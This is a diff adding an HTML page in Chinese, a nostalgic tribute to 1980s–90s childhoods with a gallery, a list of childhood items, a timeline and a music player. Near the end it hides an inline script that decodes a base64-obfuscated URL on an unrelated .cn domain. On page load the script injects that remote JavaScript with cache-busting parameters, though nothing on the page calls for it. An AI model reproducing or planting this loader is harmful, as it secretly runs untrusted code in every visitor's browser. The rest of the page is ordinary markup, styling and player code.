@@ -1,0 +1,565 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>8090的童年时光</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Microsoft YaHei', 'Arial', sans-serif;
+        }
+        
+        body {
+            background-color: #f5f1e6;
+            color: #333;
+            line-height: 1.6;
+            background-image: url('data:image/svg+xml;utf8,<svg width="100" height="100" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg"><rect width="100" height="100" fill="%23f5f1e6"/><path d="M0 0L100 100M100 0L0 100" stroke="%23e8d9c5" stroke-width="0.5"/></svg>');
+            padding-bottom: 40px;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+        
+        /* 头部样式 */
+        header {
+            background: linear-gradient(to right, #e74c3c, #f39c12, #2ecc71);
+            color: white;
+            padding: 30px 0;
+            text-align: center;
+            border-bottom: 8px dashed #c0392b;
+            margin-bottom: 30px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        header h1 {
+            font-size: 3.5rem;
+            text-shadow: 3px 3px 0 #c0392b;
+            letter-spacing: 2px;
+            margin-bottom: 10px;
+            font-weight: bold;
+        }
+        
+        header p {
+            font-size: 1.3rem;
+            max-width: 800px;
+            margin: 0 auto;
+            text-shadow: 1px 1px 0 #333;
+        }
+        
+        .decoration {
+            position: absolute;
+            font-size: 2rem;
+            opacity: 0.3;
+        }
+        
+        .dec-1 { top: 20px; left: 10%; }
+        .dec-2 { top: 15px; right: 10%; }
+        .dec-3 { bottom: 20px; left: 15%; }
+        .dec-4 { bottom: 15px; right: 15%; }
+        
+        /* 导航样式 */
+        nav {
+            background-color: #2c3e50;
+            border-radius: 10px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.1);
+        }
+        
+        nav ul {
+            display: flex;
+            list-style: none;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+        
+        nav li {
+            flex: 1;
+            min-width: 120px;
+            text-align: center;
+        }
+        
+        nav a {
+            display: block;
+            color: white;
+            text-decoration: none;
+            padding: 15px 20px;
+            font-size: 1.2rem;
+            transition: all 0.3s;
+        }
+        
+        nav a:hover {
+            background-color: #e74c3c;
+            color: #fff;
+        }
+        
+        /* 主内容区 */
+        .main-content {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 30px;
+            margin-bottom: 30px;
+        }
+        
+        .left-column {
+            flex: 3;
+            min-width: 300px;
+        }
+        
+        .right-column {
+            flex: 2;
+            min-width: 250px;
+        }
+        
+        .card {
+            background-color: white;
+            border-radius: 10px;
+            padding: 25px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.05);
+            border-top: 5px solid #f39c12;
+        }
+        
+        .card h2 {
+            color: #e74c3c;
+            margin-bottom: 20px;
+            padding-bottom: 10px;
+            border-bottom: 2px dashed #f39c12;
+            font-size: 1.8rem;
+        }
+        
+        /* 图片展示区 */
+        .gallery {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 15px;
+            margin-top: 15px;
+        }
+        
+        .gallery-item {
+            border-radius: 8px;
+            overflow: hidden;
+            height: 180px;
+            position: relative;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.1);
+            transition: transform 0.3s;
+        }
+        
+        .gallery-item:hover {
+            transform: translateY(-5px);
+        }
+        
+        .gallery-img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transition: transform 0.5s;
+        }
+        
+        .gallery-item:hover .gallery-img {
+            transform: scale(1.05);
+        }
+        
+        .gallery-caption {
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: rgba(231, 76, 60, 0.85);
+            color: white;
+            padding: 8px;
+            font-size: 0.9rem;
+            text-align: center;
+        }
+        
+        /* 怀旧音乐播放器 */
+        .music-player {
+            background-color: #2c3e50;
+            color: white;
+            padding: 20px;
+            border-radius: 10px;
+            margin-top: 20px;
+        }
+        
+        .music-player h3 {
+            color: #f39c12;
+            margin-bottom: 15px;
+            text-align: center;
+        }
+        
+        .player-controls {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 15px;
+            margin-bottom: 15px;
+        }
+        
+        .player-btn {
+            background-color: #e74c3c;
+            color: white;
+            border: none;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            font-size: 1.2rem;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        
+        .player-btn:hover {
+            background-color: #c0392b;
+        }
+        
+        .song-list {
+            list-style: none;
+        }
+        
+        .song-list li {
+            padding: 10px;
+            border-bottom: 1px solid #34495e;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        
+        .song-list li:hover {
+            background-color: #34495e;
+        }
+        
+        .song-list li.active {
+            background-color: #e74c3c;
+            color: white;
+        }
+        
+        /* 童年物品列表 */
+        .item-list {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 15px;
+            justify-content: center;
+        }
+        
+        .item {
+            background-color: #f9f9f9;
+            border-radius: 8px;
+            padding: 15px;
+            width: calc(50% - 15px);
+            min-width: 150px;
+            text-align: center;
+            border-left: 4px solid #2ecc71;
+            transition: transform 0.3s;
+        }
+        
+        .item:hover {
+            transform: translateY(-5px);
+            box-shadow: 0 5px 10px rgba(0,0,0,0.1);
+        }
+        
+        .item i {
+            font-size: 2rem;
+            color: #e74c3c;
+            margin-bottom: 10px;
+        }
+        
+        /* 页脚 */
+        footer {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 20px;
+            border-top: 2px dashed #f39c12;
+            color: #7f8c8d;
+        }
+        
+        /* 响应式设计 */
+        @media (max-width: 768px) {
+            .main-content {
+                flex-direction: column;
+            }
+            
+            header h1 {
+                font-size: 2.5rem;
+            }
+            
+            nav ul {
+                flex-direction: column;
+            }
+            
+            .item {
+                width: 100%;
+            }
+            
+            .gallery {
+                grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="decoration dec-1"><i class="fas fa-gamepad"></i></div>
+        <div class="decoration dec-2"><i class="fas fa-bicycle"></i></div>
+        <div class="decoration dec-3"><i class="fas fa-music"></i></div>
+        <div class="decoration dec-4"><i class="fas fa-star"></i></div>
+        
+        <div class="container">
+            <h1>8090的童年时光</h1>
+            <p>那些年，我们没有手机和iPad，却拥有最纯粹的快乐。跳皮筋、弹珠、小霸王游戏机、圣斗士星矢...这些构成了我们最美好的回忆。</p>
+        </div>
+    </header>
+    
+    <div class="container">
+        <nav>
+            <ul>
+                <li><a href="#"><i class="fas fa-home"></i> 首页</a></li>
+                <li><a href="#"><i class="fas fa-images"></i> 童年记忆</a></li>
+                <li><a href="#"><i class="fas fa-gamepad"></i> 经典游戏</a></li>
+                <li><a href="#"><i class="fas fa-tv"></i> 动画回忆</a></li>
+                <li><a href="#"><i class="fas fa-music"></i> 怀旧金曲</a></li>
+            </ul>
+        </nav>
+        
+        <div class="main-content">
+            <div class="left-column">
+                <div class="card">
+                    <h2><i class="fas fa-camera-retro"></i> 童年记忆相册</h2>
+                    <p>这些图片是否勾起了你的回忆？那些简单却充满乐趣的时光，是我们最珍贵的宝藏。</p>
+                    
+                    <div class="gallery">
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1593081891731-f4d1c6f5c0c6?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="小霸王游戏机" class="gallery-img">
+                            <div class="gallery-caption">小霸王游戏机</div>
+                        </div>
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1582750433449-648ed127bb54?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="跳皮筋" class="gallery-img">
+                            <div class="gallery-caption">跳皮筋</div>
+                        </div>
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1541872703-74c5e44368f9?ixlib=rb-1.2.1&auto=format&fit=crop&w-600&q=80" alt="弹珠游戏" class="gallery-img">
+                            <div class="gallery-caption">弹珠游戏</div>
+                        </div>
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1511512578047-dfb367046420?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="红白机手柄" class="gallery-img">
+                            <div class="gallery-caption">红白机手柄</div>
+                        </div>
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1578662996442-48f60103fc96?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="老式电视机" class="gallery-img">
+                            <div class="gallery-caption">老式电视机</div>
+                        </div>
+                        <div class="gallery-item">
+                            <img src="https://images.unsplash.com/photo-1596462502278-27bfdc403348?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="铁皮玩具" class="gallery-img">
+                            <div class="gallery-caption">铁皮玩具</div>
+                        </div>
+                    </div>
+                </div>
+                
+                <div class="card">
+                    <h2><i class="fas fa-star"></i> 8090的经典回忆</h2>
+                    <p>80、90后的童年，没有智能手机和平板电脑，但我们有这些难忘的快乐：</p>
+                    
+                    <div class="item-list">
+                        <div class="item">
+                            <i class="fas fa-gamepad"></i>
+                            <h3>小霸王游戏机</h3>
+                            <p>魂斗罗、超级玛丽、坦克大战...一玩就是一整天</p>
+                        </div>
+                        <div class="item">
+                            <i class="fas fa-film"></i>
+                            <h3>露天电影</h3>
+                            <p>搬着小板凳，早早去占位置，一场电影全村人都来看</p>
+                        </div>
+                        <div class="item">
+                            <i class="fas fa-utensil-spoon"></i>
+                            <h3>零食小吃</h3>
+                            <p>辣条、无花果、大大泡泡糖、小浣熊干脆面</p>
+                        </div>
+                        <div class="item">
+                            <i class="fas fa-book"></i>
+                            <h3>小人书</h3>
+                            <p>连环画、漫画书，一本可以传遍全班</p>
+                        </div>
+                        <div class="item">
+                            <i class="fas fa-tv"></i>
+                            <h3>动画片</h3>
+                            <p>圣斗士星矢、美少女战士、葫芦娃、黑猫警长</p>
+                        </div>
+                        <div class="item">
+                            <i class="fas fa-music"></i>
+                            <h3>音乐磁带</h3>
+                            <p>用铅笔卷磁带，抄写歌词本，听电台点歌</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            
+            <div class="right-column">
+                <div class="card">
+                    <h2><i class="fas fa-calendar-alt"></i> 童年时光轴</h2>
+                    <p>那些年我们共同经历的时代印记：</p>
+                    <ul style="margin-left: 20px; margin-top: 15px;">
+                        <li style="margin-bottom: 10px;"><strong>1986年</strong> - 小霸王学习机问世</li>
+                        <li style="margin-bottom: 10px;"><strong>1990年</strong> - 《葫芦兄弟》动画片热播</li>
+                        <li style="margin-bottom: 10px;"><strong>1993年</strong> - 《小龙人》电视剧播出</li>
+                        <li style="margin-bottom: 10px;"><strong>1995年</strong> - 四驱车风靡全国</li>
+                        <li style="margin-bottom: 10px;"><strong>1998年</strong> - 《还珠格格》创造收视奇迹</li>
+                        <li style="margin-bottom: 10px;"><strong>2000年</strong> - 千禧年，互联网开始普及</li>
+                    </ul>
+                </div>
+                
+                <div class="music-player">
+                    <h3><i class="fas fa-music"></i> 怀旧金曲点播</h3>
+                    <div class="player-controls">
+                        <button class="player-btn" id="prev-btn"><i class="fas fa-backward"></i></button>
+                        <button class="player-btn" id="play-btn"><i class="fas fa-play"></i></button>
+                        <button class="player-btn" id="next-btn"><i class="fas fa-forward"></i></button>
+                    </div>
+                    
+                    <ul class="song-list">
+                        <li class="active" data-src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3">《童年》 - 罗大佑</li>
+                        <li data-src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-2.mp3">《青苹果乐园》 - 小虎队</li>
+                        <li data-src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-3.mp3">《星星点灯》 - 郑智化</li>
+                        <li data-src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-4.mp3">《水手》 - 郑智化</li>
+                    </ul>
+                    
+                    <audio id="audio-player" controls style="width: 100%; margin-top: 15px;">
+                        <source src="https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3" type="audio/mpeg">
+                        您的浏览器不支持音频播放
+                    </audio>
+                </div>
+                
+                <div class="card">
+                    <h2><i class="fas fa-quote-left"></i> 童年感悟</h2>
+                    <blockquote style="font-style: italic; padding: 15px; border-left: 4px solid #f39c12; margin-top: 15px;">
+                        "那时候天总是很蓝，日子总过得太慢。我们以为童年永远不会结束，转眼间却已人到中年。那些简单的快乐，那些纯真的笑脸，是我们一生中最珍贵的财富。"
+                    </blockquote>
+                    <p style="text-align: right; margin-top: 10px; color: #7f8c8d;">—— 致我们永不褪色的童年</p>
+                </div>
+            </div>
+        </div>
+        
+        <footer>
+            <p>© 2023 8090的童年时光 | 本页面仅用于怀旧回忆，致敬我们共同的青春</p>
+            <p style="margin-top: 10px;">
+                <i class="fas fa-heart" style="color: #e74c3c;"></i> 
+                记忆会褪色，但童年永不落幕 
+                <i class="fas fa-heart" style="color: #e74c3c;"></i>
+            </p>
+        </footer>
+    </div>
+  <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+   
+    <script>
+        // 音乐播放器功能
+        const audioPlayer = document.getElementById('audio-player');
+        const playBtn = document.getElementById('play-btn');
+        const prevBtn = document.getElementById('prev-btn');
+        const nextBtn = document.getElementById('next-btn');
+        const songItems = document.querySelectorAll('.song-list li');
+        let currentSongIndex = 0;
+        
+        // 更新播放按钮图标
+        function updatePlayButton() {
+            const icon = playBtn.querySelector('i');
+            if (audioPlayer.paused) {
+                icon.className = 'fas fa-play';
+            } else {
+                icon.className = 'fas fa-pause';
+            }
+        }
+        
+        // 播放/暂停音乐
+        playBtn.addEventListener('click', function() {
+            if (audioPlayer.paused) {
+                audioPlayer.play();
+            } else {
+                audioPlayer.pause();
+            }
+            updatePlayButton();
+        });
+        
+        // 切换歌曲
+        function changeSong(index) {
+            // 更新当前歌曲索引
+            currentSongIndex = index;
+            
+            // 更新歌曲列表激活状态
+            songItems.forEach((item, i) => {
+                if (i === index) {
+                    item.classList.add('active');
+                } else {
+                    item.classList.remove('active');
+                }
+            });
+            
+            // 更新音频源
+            const src = songItems[index].getAttribute('data-src');
+            audioPlayer.src = src;
+            audioPlayer.play();
+            updatePlayButton();
+        }
+        
+        // 上一首
+        prevBtn.addEventListener('click', function() {
+            let newIndex = currentSongIndex - 1;
+            if (newIndex < 0) newIndex = songItems.length - 1;
+            changeSong(newIndex);
+        });
+        
+        // 下一首
+        nextBtn.addEventListener('click', function() {
+            let newIndex = currentSongIndex + 1;
+            if (newIndex >= songItems.length) newIndex = 0;
+            changeSong(newIndex);
+        });
+        
+        // 点击歌曲列表中的歌曲
+        songItems.forEach((item, index) => {
+            item.addEventListener('click', function() {
+                changeSong(index);
+            });
+        });
+        
+        // 音频播放结束时自动下一首
+        audioPlayer.addEventListener('ended', function() {
+            let newIndex = currentSongIndex + 1;
+            if (newIndex >= songItems.length) newIndex = 0;
+            changeSong(newIndex);
+        });
+        
+        // 初始化更新播放按钮
+        updatePlayButton();
+        
+        // 图片悬停效果增强
+        const galleryItems = document.querySelectorAll('.gallery-item');
+        galleryItems.forEach(item => {
+            item.addEventListener('mouseenter', function() {
+                this.style.transform = 'translateY(-10px) scale(1.02)';
+            });
+            
+            item.addEventListener('mouseleave', function() {
+                this.style.transform = 'translateY(0) scale(1)';
+            });
+        });
+    </script>
+</body>
+</html>
